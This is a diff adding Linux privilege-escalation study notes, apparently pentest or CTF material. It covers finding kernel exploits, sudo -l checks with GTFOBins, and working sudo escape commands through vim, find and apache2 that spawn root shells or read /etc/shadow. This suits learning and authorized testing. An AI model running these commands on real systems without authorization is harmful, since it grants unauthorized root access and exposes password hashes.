@@ -172,3 +172,147 @@ find / -name "*.log" 2>/dev/null
 ```
 
 Search for configuration, backup, and log files that may contain useful information.
+
+# Kernel Exploits
+
+## Idea
+
+Exploit a vulnerability in the Linux Kernel version to gain `root` privileges.
+
+---
+
+## Methodology
+
+### 1. Identify Kernel Version
+
+```bash
+uname -a
+```
+
+---
+
+### 2. Search For Exploits
+
+Use:
+
+```bash
+searchsploit <kernel version>
+```
+
+Other sources:
+
+- Google
+- Exploit-DB
+- Linux Exploit Suggester
+
+---
+
+### 3. Run The Exploit
+
+After confirming the exploit matches the target system:
+
+```bash
+./exploit
+```
+
+**Result**
+
+- Gain root privileges.
+
+---
+
+## Notes
+
+- Make sure the exploit matches the kernel version.
+- Some kernel exploits can crash the system.
+- Understand the exploit before running it.
+
+---
+
+# Sudo Privileges
+
+## Check Sudo Permissions
+
+```bash
+sudo -l
+```
+
+**Purpose**
+
+- List commands that can be executed with `sudo`.
+- Identify binaries that can be abused for privilege escalation.
+
+---
+
+## GTFOBins
+
+https://gtfobins.github.io/
+
+**Idea**
+
+- Search allowed sudo binaries in GTFOBins to find possible privilege escalation techniques.
+
+---
+
+# Exploiting Program Features
+
+Some programs do not have a direct exploit, but their built-in features can be abused for privilege escalation.
+
+---
+
+## Examples
+
+- `vim`
+- `find`
+- `tar`
+- `zip`
+- `apache2`
+
+---
+
+## Idea
+
+Look for options that allow:
+
+- Execute commands.
+- Read sensitive files.
+- Write files.
+- Load alternative configurations.
+
+---
+
+## Execution Examples
+
+### Vim
+
+```bash
+sudo vim -c ':!/bin/sh'
+```
+
+**Result**
+
+- Root shell.
+
+---
+
+### Find
+
+```bash
+sudo find . -exec /bin/sh \; -quit
+```
+
+**Result**
+
+- Root shell.
+
+---
+
+### Apache2
+
+```bash
+sudo apache2 -f /etc/shadow
+```
+
+**Idea**
+
+- Abuse program options to access sensitive information.
